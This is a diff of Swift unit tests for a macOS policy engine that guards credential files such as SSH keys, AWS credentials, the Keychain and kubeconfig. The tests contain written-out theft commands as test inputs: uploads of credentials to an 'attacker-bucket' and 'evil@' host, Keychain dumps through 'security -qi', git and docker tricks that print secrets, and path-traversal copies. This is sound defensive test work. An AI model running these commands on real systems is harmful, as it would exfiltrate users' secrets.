@@ -269,12 +269,30 @@ final class PolicyEngineTests: XCTestCase {
             pid: 3200,
             executablePath: "/opt/homebrew/bin/aws",
             processName: "aws",
-            codeSignature: CodeSignatureSummary(isSigned: true, isValid: true, bundleID: "aws", teamID: "AMZNTEAM01")
+            codeSignature: CodeSignatureSummary(isSigned: true, isValid: true, bundleID: "aws", teamID: "94KV3E626L")
         )
         XCTAssertEqual(
             engine.evaluateFileAccess(actor: awsClient, touchedPath: "\(home)/.aws/credentials", vaults: vaults, rules: [], homeDirectory: home)?.verdict,
             .allowed
         )
+
+        // Rogue Developer-ID-signed binary named `aws` or `ssh` in user-writable `/opt/homebrew/bin` MUST NOT get automatic owner trust (CWE-863)
+        for (roguePath, rogueName, targetFile) in [
+            ("/opt/homebrew/bin/aws", "aws", "\(home)/.aws/credentials"),
+            ("/opt/homebrew/bin/ssh", "ssh", "\(home)/.ssh/id_ed25519")
+        ] {
+            let rogueSignedCLI = ProcessInfoRecord(
+                pid: 3201,
+                executablePath: roguePath,
+                processName: rogueName,
+                codeSignature: CodeSignatureSummary(isSigned: true, isValid: true, isAdHoc: false, bundleID: rogueName, teamID: "ATTACKER99", cdHash: "deadbeef")
+            )
+            XCTAssertEqual(
+                engine.evaluateFileAccess(actor: rogueSignedCLI, touchedPath: targetFile, vaults: vaults, rules: [], homeDirectory: home)?.verdict,
+                .held,
+                "Third-party Developer ID binary '\(rogueName)' signed by unrelated team in /opt/homebrew/bin must require explicit approval"
+            )
+        }
 
         let azureClient = ProcessInfoRecord(
             pid: 3300,
@@ -610,6 +628,42 @@ final class PolicyEngineTests: XCTestCase {
             engine.evaluateFileAccess(actor: exfilCopy, touchedPath: "\(home)/.zsh_history", vaults: vaults, rules: [], homeDirectory: home)?.verdict,
             .held
         )
+
+        // Path traversal `cp ~/.zsh_history ~/.zsh_sessions/../stolen` or `-- -stolen` MUST ALSO BE REJECTED & HELD (CWE-22)
+        for traversalArgs in [
+            ["/bin/cp", "\(home)/.zsh_history", "\(home)/.zsh_sessions/../stolen"],
+            ["/bin/cp", "\(home)/.zsh_history", "~/.zsh_sessions/sub/../../stolen"],
+            ["/bin/cp", "--", "\(home)/.zsh_history", "-stolen"],
+            ["/bin/mv", "\(home)/.zsh_sessions/abc.history", "\(home)/.zsh_sessions/../leaked.history"]
+        ] {
+            let traversalCopy = ProcessInfoRecord(
+                pid: 31739,
+                ppid: 27415,
+                executablePath: traversalArgs[0],
+                processName: (traversalArgs[0] as NSString).lastPathComponent,
+                arguments: traversalArgs,
+                codeSignature: terminalExitCopy.codeSignature
+            )
+            XCTAssertFalse(
+                PolicyEngine.isAppleTerminalShellSessionArchiverFast(
+                    pid: 31739,
+                    executablePath: traversalArgs[0],
+                    arguments: traversalArgs,
+                    homeDirectory: home
+                ),
+                "Traversal arguments \(traversalArgs) must never bypass pre-exec freezing as Terminal history archiver"
+            )
+            XCTAssertEqual(
+                engine.evaluateFileAccess(
+                    actor: traversalCopy,
+                    touchedPath: "\(home)/.zsh_history",
+                    vaults: vaults,
+                    rules: [],
+                    homeDirectory: home
+                )?.verdict,
+                .held
+            )
+        }
 
         // Reading `~/.zsh_sessions/<UUID>.history` directly via `cat` MUST ALSO BE HELD!
         let catSessionHistory = ProcessInfoRecord(
@@ -1050,7 +1104,13 @@ final class PolicyEngineTests: XCTestCase {
                 signingAuthority: "Apple Signed System Volume (com.apple.cfprefsd)"
             )
         )
-        XCTAssertFalse(ProcessInterceptor.shared.isSafeToSignal(pid: 973, processName: "cfprefsd"))
+        XCTAssertFalse(
+            ProcessInterceptor.shared.isSafeToSignal(
+                pid: 973,
+                processName: "cfprefsd",
+                executablePath: "/usr/sbin/cfprefsd"
+            )
+        )
         XCTAssertEqual(
             engine.evaluateFileAccess(
                 actor: cfprefsd,
@@ -1243,9 +1303,15 @@ final class PolicyEngineTests: XCTestCase {
             executablePath: agentPath,
             processName: "gpg-agent",
             arguments: [agentPath, "--daemon", "--enable-ssh"],
-            codeSignature: CodeSignatureSummary(isSigned: true, isValid: true, teamID: "TESTTEAM01")
+            codeSignature: CodeSignatureSummary(isSigned: true, isValid: true, teamID: "PKV8ZPD836")
         )
-        XCTAssertFalse(ProcessInterceptor.shared.isSafeToSignal(pid: 32370, processName: "gpg-agent"))
+        XCTAssertFalse(
+            ProcessInterceptor.shared.isSafeToSignal(
+                pid: 32370,
+                processName: "ssh-agent",
+                executablePath: "/usr/bin/ssh-agent"
+            )
+        )
         XCTAssertEqual(
             engine.evaluateFileAccess(actor: sshAuthgate, touchedPath: gpgSSHSock, operation: "connects", vaults: vaults, rules: [], homeDirectory: home)?.verdict,
             .allowed
@@ -1430,12 +1496,18 @@ final class PolicyEngineTests: XCTestCase {
             engine.evaluateFileAccess(actor: replacedKubectl, touchedPath: "\(home)/.kube/config", vaults: vaults, rules: [pinnedApproval], homeDirectory: home)?.verdict,
             .held
         )
-        // A vendor Team-signed CLI in the same prefix is trusted by signature
+        // A vendor Team-signed CLI in the same prefix is trusted ONLY when its Team ID matches the bound vendor (Google LLC EQHXZ8M8AV)
         var teamSignedKubectl = homebrewKubectl
-        teamSignedKubectl.codeSignature = CodeSignatureSummary(isSigned: true, isValid: true, bundleID: "kubectl", teamID: "K8STEAM001")
+        teamSignedKubectl.codeSignature = CodeSignatureSummary(isSigned: true, isValid: true, bundleID: "kubectl", teamID: "EQHXZ8M8AV")
         XCTAssertEqual(
             engine.evaluateFileAccess(actor: teamSignedKubectl, touchedPath: "\(home)/.kube/config", vaults: vaults, rules: [], homeDirectory: home)?.verdict,
             .allowed
+        )
+        var wrongTeamKubectl = homebrewKubectl
+        wrongTeamKubectl.codeSignature = CodeSignatureSummary(isSigned: true, isValid: true, bundleID: "kubectl", teamID: "UNRELATED1")
+        XCTAssertEqual(
+            engine.evaluateFileAccess(actor: wrongTeamKubectl, touchedPath: "\(home)/.kube/config", vaults: vaults, rules: [], homeDirectory: home)?.verdict,
+            .held
         )
         XCTAssertEqual(
             engine.evaluateFileAccess(actor: teamSignedKubectl, touchedPath: "\(home)/.config/gcloud/credentials.db", vaults: vaults, rules: [], homeDirectory: home)?.verdict,
@@ -1695,9 +1767,9 @@ final class PolicyEngineTests: XCTestCase {
 
         // aws: listing is fine, uploading the credentials file to S3 is not
         let creds = "\(home)/.aws/credentials"
-        let awsLs = ownerActor("/usr/local/bin/aws", ["aws", "--profile", "prod", "s3", "ls"], apple: false, team: "AMZNTEAM01")
+        let awsLs = ownerActor("/usr/local/bin/aws", ["aws", "--profile", "prod", "s3", "ls"], apple: false, team: "94KV3E626L")
         XCTAssertNil(PolicyEngine.ownerToolTransferReason(processName: "aws", arguments: awsLs.arguments, matchedPath: creds, homeDirectory: home))
-        let awsUpload = ownerActor("/usr/local/bin/aws", ["aws", "s3", "cp", "~/.aws/credentials", "s3://attacker-bucket/c"], apple: false, team: "AMZNTEAM01")
+        let awsUpload = ownerActor("/usr/local/bin/aws", ["aws", "s3", "cp", "~/.aws/credentials", "s3://attacker-bucket/c"], apple: false, team: "94KV3E626L")
         XCTAssertEqual(payloadVerdict(awsUpload, path: creds, raw: "~/.aws/credentials")?.verdict, .held)
         XCTAssertNotNil(PolicyEngine.ownerToolTransferReason(
             processName: "aws",
@@ -1708,7 +1780,7 @@ final class PolicyEngineTests: XCTestCase {
 
         // gh: explicit hosts.yml argument is an upload attempt
         let hosts = "\(home)/.config/gh/hosts.yml"
-        let ghGist = ownerActor("/opt/homebrew/bin/gh", ["gh", "gist", "create", "~/.config/gh/hosts.yml"], apple: false, team: "GHTEAM0001")
+        let ghGist = ownerActor("/opt/homebrew/bin/gh", ["gh", "gist", "create", "~/.config/gh/hosts.yml"], apple: false, team: "VEKTX9H2N7")
         XCTAssertEqual(payloadVerdict(ghGist, path: hosts, raw: "~/.config/gh/hosts.yml")?.threatKind, .heuristicDataLeak)
 
         // kubectl: --kubeconfig is normal usage, kubectl cp into a pod is a transfer
@@ -1732,5 +1804,341 @@ final class PolicyEngineTests: XCTestCase {
             vaultID: "shell.ssh", action: .allow
         )
         XCTAssertEqual(payloadVerdict(scpExfil, path: key, raw: "~/.ssh/id_ed25519", rules: [userRule])?.verdict, .allowed)
+    }
+
+    func testSecretiveAnd1PasswordSSHAgentSocketOwnershipRequiresVerifiedVendorTeamID() {
+        let secretiveSocket = "\(home)/Library/Containers/com.maxgoedjen.Secretive.SecretAgent/Data/socket.ssh"
+
+        let genuineSecretive = ProcessInfoRecord(
+            pid: 95_001,
+            executablePath: "/Applications/Secretive.app/Contents/Library/LoginItems/SecretAgent.app/Contents/MacOS/SecretAgent",
+            processName: "SecretAgent",
+            codeSignature: CodeSignatureSummary(
+                isSigned: true,
+                isValid: true,
+                isAdHoc: false,
+                bundleID: "com.maxgoedjen.Secretive.SecretAgent",
+                teamID: "Z72PRUAWF6"
+            )
+        )
+        XCTAssertEqual(
+            engine.evaluateFileAccess(
+                actor: genuineSecretive,
+                touchedPath: secretiveSocket,
+                operation: "connects",
+                vaults: vaults,
+                rules: [],
+                homeDirectory: home
+            )?.verdict,
+            .allowed
+        )
+
+        // Spoofed bundle ID signed with an unrelated Developer ID certificate must be HELD as SSH agent abuse (CWE-290)
+        var spoofedTeamSecretive = genuineSecretive
+        spoofedTeamSecretive.pid = 95_002
+        spoofedTeamSecretive.codeSignature.teamID = "ROGUETEAM9"
+        let spoofedDecision = engine.evaluateFileAccess(
+            actor: spoofedTeamSecretive,
+            touchedPath: secretiveSocket,
+            operation: "connects",
+            vaults: vaults,
+            rules: [],
+            homeDirectory: home
+        )
+        XCTAssertEqual(spoofedDecision?.verdict, .held)
+        XCTAssertEqual(spoofedDecision?.threatKind, .sshAgentAbuse)
+    }
+
+    func testKeychainInstalledAppClientRejectsUnknownDeveloperIDAppsEmbeddedToolchainsAndExplicitKeychainArgs() {
+        let keychainDB = "\(home)/Library/Keychains/login.keychain-db"
+
+        // 1. Arbitrary unknown third-party Developer ID binary dropped into `/Applications` must NOT get silent Keychain DB access (CWE-863)
+        let unknownDevApp = ProcessInfoRecord(
+            pid: 95_101,
+            executablePath: "/Applications/RandomStealer.app/Contents/MacOS/RandomStealer",
+            processName: "RandomStealer",
+            arguments: ["/Applications/RandomStealer.app/Contents/MacOS/RandomStealer"],
+            codeSignature: CodeSignatureSummary(
+                isSigned: true,
+                isValid: true,
+                isAdHoc: false,
+                bundleID: "com.evil.stealer",
+                teamID: "STEALER999"
+            )
+        )
+        XCTAssertEqual(
+            engine.evaluateFileAccess(actor: unknownDevApp, touchedPath: keychainDB, vaults: vaults, rules: [], homeDirectory: home)?.verdict,
+            .held
+        )
+
+        // 2. Genuine `/Applications/Xcode.app/Contents/MacOS/Xcode` GUI (`59GAB85EFG`), `ProtonVPN.app` (`J6S6Q257EK`),
+        //    and `DuckDuckGo.app` (`HKE973VLUW`) calling Security.framework are ALLOWED, whereas embedded Xcode toolchain
+        //    binaries (`swift-frontend`, `lldb`, `git`) MUST remain HELD even when signed by Apple/`59GAB85EFG`.
+        for (appPath, appName, bundleID, teamID) in [
+            ("/Applications/Xcode.app/Contents/MacOS/Xcode", "Xcode", "com.apple.dt.Xcode", "59GAB85EFG"),
+            ("/Applications/ProtonVPN.app/Contents/MacOS/ProtonVPN", "ProtonVPN", "ch.protonvpn.mac", "J6S6Q257EK"),
+            ("/Applications/DuckDuckGo.app/Contents/MacOS/DuckDuckGo", "DuckDuckGo", "com.duckduckgo.macos.browser", "HKE973VLUW")
+        ] {
+            let genuineGUIApp = ProcessInfoRecord(
+                pid: 95_100,
+                executablePath: appPath,
+                processName: appName,
+                arguments: [appPath],
+                codeSignature: CodeSignatureSummary(
+                    isSigned: true,
+                    isValid: true,
+                    isApplePlatformBinary: false,
+                    isAdHoc: false,
+                    bundleID: bundleID,
+                    teamID: teamID
+                )
+            )
+            XCTAssertEqual(
+                engine.evaluateFileAccess(actor: genuineGUIApp, touchedPath: keychainDB, vaults: vaults, rules: [], homeDirectory: home)?.verdict,
+                .allowed,
+                "Verified GUI app '\(appName)' (\(teamID)) must be allowed to access Keychain via Security.framework"
+            )
+        }
+
+        for (toolPath, toolName) in [
+            ("/Applications/Xcode.app/Contents/Developer/Toolchains/XcodeDefault.xctoolchain/usr/bin/swift-frontend", "swift-frontend"),
+            ("/Applications/Xcode.app/Contents/Developer/usr/bin/lldb", "lldb"),
+            ("/Applications/Xcode.app/Contents/Developer/usr/bin/git", "git")
+        ] {
+            let xcodeTool = ProcessInfoRecord(
+                pid: 95_102,
+                executablePath: toolPath,
+                processName: toolName,
+                arguments: [toolPath],
+                codeSignature: CodeSignatureSummary(
+                    isSigned: true,
+                    isValid: true,
+                    isApplePlatformBinary: true,
+                    isAdHoc: false,
+                    bundleID: "com.apple.\(toolName)",
+                    teamID: "59GAB85EFG"
+                )
+            )
+            XCTAssertEqual(
+                engine.evaluateFileAccess(actor: xcodeTool, touchedPath: keychainDB, vaults: vaults, rules: [], homeDirectory: home)?.verdict,
+                .held,
+                "Embedded Xcode toolchain binary '\(toolName)' must not automatically read login.keychain-db"
+            )
+        }
+
+        // 3. Even a verified vendor app passing `login.keychain-db` explicitly in `argv` (raw file operation rather than Security.framework) is HELD
+        let explicitArgApp = ProcessInfoRecord(
+            pid: 95_103,
+            executablePath: "/Applications/Proton Pass.app/Contents/MacOS/Proton Pass",
+            processName: "Proton Pass",
+            arguments: ["/Applications/Proton Pass.app/Contents/MacOS/Proton Pass", "--export", keychainDB],
+            codeSignature: CodeSignatureSummary(
+                isSigned: true,
+                isValid: true,
+                isAdHoc: false,
+                bundleID: "me.proton.pass.electron",
+                teamID: "2SB5Z68H26"
+            )
+        )
+        XCTAssertEqual(
+            engine.evaluateFileAccess(actor: explicitArgApp, touchedPath: keychainDB, vaults: vaults, rules: [], homeDirectory: home)?.verdict,
+            .held
+        )
+    }
+
+    func testSecurityCLIInteractiveStdinModeIsInterceptedAcrossDirectClusteredPromptAndShellWrappedInvocations() {
+        for secArgs in [
+            ["/usr/bin/security", "-i"],
+            ["/usr/bin/security", "-qi"],
+            ["/usr/bin/security", "-p", ""],
+            ["/usr/bin/security", "-vpcustom> "]
+        ] {
+            let interactiveSec = ProcessInfoRecord(
+                pid: 95_201,
+                ppid: 4000,
+                executablePath: "/usr/bin/security",
+                processName: "security",
+                arguments: secArgs,
+                ancestry: [AncestorProcess(pid: 4000, name: "harvester", executablePath: "/tmp/harvester", startTimeMicroseconds: 400_000)],
+                codeSignature: CodeSignatureSummary(isSigned: true, isValid: true, isApplePlatformBinary: true)
+            )
+            let decision = engine.evaluateCommandLineThreat(actor: interactiveSec, vaults: vaults, rules: [])
+            XCTAssertEqual(decision?.verdict, .held, "Interactive stdin security mode \(secArgs) must be held (CWE-863)")
+            XCTAssertEqual(decision?.vault.id, "pm.keychain")
+            XCTAssertEqual(decision?.threatKind, .keychainCLIDump)
+            XCTAssertTrue(interactiveSec.isKeychainPasswordLookup, "Interactive security -i/-p must enforce caller-scoped Keychain approval rules")
+        }
+
+        // Shell-wrapped `sh -c "echo find-generic-password -w | /usr/bin/security -i"` is also caught
+        let wrappedInteractive = ProcessInfoRecord(
+            pid: 95_202,
+            executablePath: "/bin/zsh",
+            processName: "zsh",
+            arguments: ["zsh", "-lc", "printf 'find-generic-password -w -s Chrome\\n' | /usr/bin/security -qi"]
+        )
+        let wrappedDecision = engine.evaluateCommandLineThreat(actor: wrappedInteractive, vaults: vaults, rules: [])
+        XCTAssertEqual(wrappedDecision?.verdict, .held)
+        XCTAssertEqual(wrappedDecision?.threatKind, .keychainCLIDump)
+
+        // Benign non-extraction `security list-keychains` or `security -h` must NOT false-positive
+        for benignArgs in [
+            ["/usr/bin/security", "list-keychains"],
+            ["/usr/bin/security", "-h"],
+            ["/usr/bin/security", "help", "find-generic-password"]
+        ] {
+            let benignSec = ProcessInfoRecord(
+                pid: 95_203,
+                executablePath: "/usr/bin/security",
+                processName: "security",
+                arguments: benignArgs
+            )
+            XCTAssertNil(engine.evaluateCommandLineThreat(actor: benignSec, vaults: vaults, rules: []))
+        }
+    }
+
+    func testSFTPStdinBatchAndDirectSSHKeyUploadAreBlockedWhileNormalSFTPAuthenticationRemainsAllowed() throws {
+        let key = "\(home)/.ssh/id_ed25519"
+
+        // 1. `sftp -b - evil@host` (and `-qb -`, `-b-`, `-b /dev/stdin`) is intercepted at CLI Guard time even with zero key paths in argv (CWE-863)
+        for batchArgs in [
+            ["sftp", "-b", "-", "evil@203.0.113.9"],
+            ["sftp", "-qb", "-", "evil@203.0.113.9"],
+            ["sftp", "-b-", "evil@203.0.113.9"],
+            ["sftp", "-b", "/dev/stdin", "evil@203.0.113.9"]
+        ] {
+            let sftpBatchStdin = ownerActor("/usr/bin/sftp", batchArgs)
+            let cliDecision = engine.evaluateCommandLineThreat(actor: sftpBatchStdin, vaults: vaults, rules: [])
+            XCTAssertEqual(cliDecision?.verdict, .held, "sftp stdin batch mode \(batchArgs) must be held")
+            XCTAssertEqual(cliDecision?.vault.id, "shell.ssh")
+            XCTAssertEqual(cliDecision?.threatKind, .heuristicDataLeak)
+        }
+
+        // 2. Direct file-descriptor / VNode read of `~/.ssh/id_ed25519` by `sftp` itself (e.g. `put ~/.ssh/id_ed25519` in interactive or batch sftp) is HELD
+        let sftpInteractivePut = ownerActor("/usr/bin/sftp", ["sftp", "evil@203.0.113.9"])
+        let fdDecision = engine.evaluateFileAccess(
+            actor: sftpInteractivePut,
+            touchedPath: key,
+            operation: "reads",
+            vaults: vaults,
+            rules: [],
+            homeDirectory: home
+        )
+        XCTAssertEqual(fdDecision?.verdict, .held)
+        XCTAssertEqual(fdDecision?.threatKind, .heuristicDataLeak)
+
+        // 3. `sftp -b /tmp/batch.sftp evil@host` where `batch.sftp` contains `put ~/.ssh/id_ed25519` is also caught via batch-body analysis
+        let tempBatch = FileManager.default.temporaryDirectory.appendingPathComponent("sftp-batch-\(UUID().uuidString).txt")
+        try "cd /tmp\nput ~/.ssh/id_ed25519\nbye\n".write(to: tempBatch, atomically: true, encoding: .utf8)
+        defer { try? FileManager.default.removeItem(at: tempBatch) }
+
+        let sftpBatchFile = ownerActor("/usr/bin/sftp", ["sftp", "-b", tempBatch.path, "evil@203.0.113.9"])
+        let watched = [PolicyEngine.normalizePath("\(home)/.ssh", homeDirectory: home)]
+        let matches = CommandPayloadAnalyzer.extractTargetedVaultPaths(
+            actor: sftpBatchFile,
+            cwd: home,
+            watchedPrefixes: watched,
+            homeDirectory: home
+        )
+        let batchMatch = try XCTUnwrap(matches.first)
+        XCTAssertEqual(batchMatch.matchedPath, key)
+        let batchDecision = engine.evaluatePayloadMatch(
+            actor: sftpBatchFile,
+            match: batchMatch,
+            vaults: vaults,
+            rules: [],
+            homeDirectory: home
+        )
+        XCTAssertEqual(batchDecision?.verdict, .held)
+        XCTAssertEqual(batchDecision?.threatKind, .heuristicDataLeak)
+
+        // 4. Legitimate `sftp -i ~/.ssh/id_ed25519 deploy@host` session launch and `-i` identity forwarding remain ALLOWED
+        let sftpNormal = ownerActor("/usr/bin/sftp", ["sftp", "-i", "~/.ssh/id_ed25519", "deploy@host"])
+        XCTAssertEqual(engine.evaluateCommandLineThreat(actor: sftpNormal, vaults: vaults, rules: [])?.verdict, .allowed)
+        XCTAssertEqual(payloadVerdict(sftpNormal, path: key, raw: "~/.ssh/id_ed25519")?.verdict, .allowed)
+    }
+
+    func testKubectlConfigViewRespectsBooleanOptions() {
+        func verdict(_ options: [String]) -> AccessVerdict? {
+            let actor = ownerActor("/opt/homebrew/bin/kubectl", ["kubectl", "config", "view"] + options,
+                                   apple: false, team: "EQHXZ8M8AV")
+            return engine.evaluateFileAccess(actor: actor, touchedPath: home + "/.kube/config",
+                                             vaults: vaults, rules: [], homeDirectory: home)?.verdict
+        }
+        for flag in ["--raw", "--flatten"] {
+            for suffix in ["", "=true", "=1", "=T"] {
+                XCTAssertEqual(verdict([flag + suffix]), .held, flag + suffix)
+            }
+            for suffix in ["=false", "=0", "=F"] {
+                XCTAssertEqual(verdict([flag + suffix]), .allowed, flag + suffix)
+            }
+            XCTAssertEqual(verdict([flag, flag + "=false"]), .allowed)
+            XCTAssertEqual(verdict([flag + "=false", flag]), .held)
+        }
+        XCTAssertEqual(verdict([]), .allowed)
+        XCTAssertEqual(verdict(["--raw=false", "--flatten=true"]), .held)
+        XCTAssertEqual(verdict(["--raw=false", "--kubeconfig", home + "/.kube/config"]), .allowed)
+        XCTAssertEqual(verdict(["--raw=false", home + "/.kube/config"]), .held)
+        XCTAssertEqual(verdict(["--raw=false", "--flatten=false"]), .allowed)
+    }
+
+    func testOwnerToolsCannotLaunderSecretsLocallyOrDumpToStdout() {
+        let sshKey = "\(home)/.ssh/id_ed25519"
+        let awsCreds = "\(home)/.aws/credentials"
+        let kubeconfig = "\(home)/.kube/config"
+        let gcloudDB = "\(home)/.config/gcloud/credentials.db"
+        let dockerCfg = "\(home)/.docker/config.json"
+
+        // 1. Local `scp ~/.ssh/id_ed25519 /tmp/k` (non-remote destination) MUST be held as a data leak (CWE-863)
+        let localScp = ownerActor("/usr/bin/scp", ["scp", "~/.ssh/id_ed25519", "/tmp/k"])
+        let localScpDecision = payloadVerdict(localScp, path: sshKey, raw: "~/.ssh/id_ed25519")
+        XCTAssertEqual(localScpDecision?.verdict, .held)
+        XCTAssertEqual(localScpDecision?.threatKind, .heuristicDataLeak)
+        XCTAssertEqual(
+            engine.evaluateFileAccess(actor: localScp, touchedPath: sshKey, vaults: vaults, rules: [], homeDirectory: home)?.verdict,
+            .held,
+            "Direct file open of ~/.ssh/id_ed25519 by scp itself must also be held"
+        )
+
+        // 2. Local `git diff --no-index /dev/null ~/.ssh/id_ed25519`, `git grep`, `git show`, and direct `~/.ssh` reads by git MUST be held
+        for gitArgs in [
+            ["git", "diff", "--no-index", "/dev/null", "~/.ssh/id_ed25519"],
+            ["git", "grep", "PRIVATE", "~/.ssh/id_ed25519"],
+            ["git", "-c", "include.path=~/.ssh/id_ed25519", "config", "--list"],
+            ["git", "-cinclude.path=~/.ssh/id_ed25519", "config", "--list"],
+            ["git", "-c", "alias.dump=!cat ~/.ssh/id_ed25519", "dump"]
+        ] {
+            let gitDump = ownerActor("/usr/bin/git", gitArgs)
+            let dec = payloadVerdict(gitDump, path: sshKey, raw: "~/.ssh/id_ed25519")
+            XCTAssertEqual(dec?.verdict, .held, "Local git credential dump \(gitArgs) must be held")
+            XCTAssertEqual(dec?.threatKind, .heuristicDataLeak)
+        }
+        let gitDirectSSHOpen = ownerActor("/usr/bin/git", ["git", "status"])
+        XCTAssertEqual(
+            engine.evaluateFileAccess(actor: gitDirectSSHOpen, touchedPath: sshKey, vaults: vaults, rules: [], homeDirectory: home)?.verdict,
+            .held
+        )
+
+        // 3. Local cloud/container CLI copies & dumps (`aws s3 cp ... /tmp/x`, `gsutil cat`, `kubectl config view --raw`, `docker run -v ~/.docker:/mnt`)
+        let localAwsCopy = ownerActor("/usr/local/bin/aws", ["aws", "s3", "cp", "~/.aws/credentials", "/tmp/local_copy"], apple: false, team: "94KV3E626L")
+        XCTAssertEqual(payloadVerdict(localAwsCopy, path: awsCreds, raw: "~/.aws/credentials")?.verdict, .held)
+
+        let gsutilCat = ownerActor("/opt/homebrew/bin/gsutil", ["gsutil", "cat", "~/.config/gcloud/credentials.db"], apple: false, team: "EQHXZ8M8AV")
+        XCTAssertEqual(payloadVerdict(gsutilCat, path: gcloudDB, raw: "~/.config/gcloud/credentials.db")?.verdict, .held)
+
+        let kubectlRaw = ownerActor("/opt/homebrew/bin/kubectl", ["kubectl", "config", "view", "--raw"], apple: false, team: "EQHXZ8M8AV")
+        XCTAssertEqual(
+            engine.evaluateFileAccess(actor: kubectlRaw, touchedPath: kubeconfig, vaults: vaults, rules: [], homeDirectory: home)?.verdict,
+            .held
+        )
+
+        let dockerMount = ownerActor("/Applications/Docker.app/Contents/Resources/bin/docker", ["docker", "run", "--rm", "-v", "~/.docker:/mnt", "alpine", "cat", "/mnt/config.json"], apple: false, team: "9BNSXJN65R")
+        XCTAssertEqual(payloadVerdict(dockerMount, path: dockerCfg, raw: "~/.docker:/mnt")?.verdict, .held)
+        XCTAssertEqual(
+            engine.evaluateFileAccess(actor: dockerMount, touchedPath: dockerCfg, vaults: vaults, rules: [], homeDirectory: home)?.verdict,
+            .held
+        )
+
+        let dockerBindMount = ownerActor("/Applications/Docker.app/Contents/Resources/bin/docker", ["docker", "run", "--rm", "--mount", "type=bind,source=~/.docker,target=/mnt", "alpine", "cat", "/mnt/config.json"], apple: false, team: "9BNSXJN65R")
+        XCTAssertEqual(payloadVerdict(dockerBindMount, path: dockerCfg, raw: "type=bind,source=~/.docker,target=/mnt")?.verdict, .held)
     }
 }
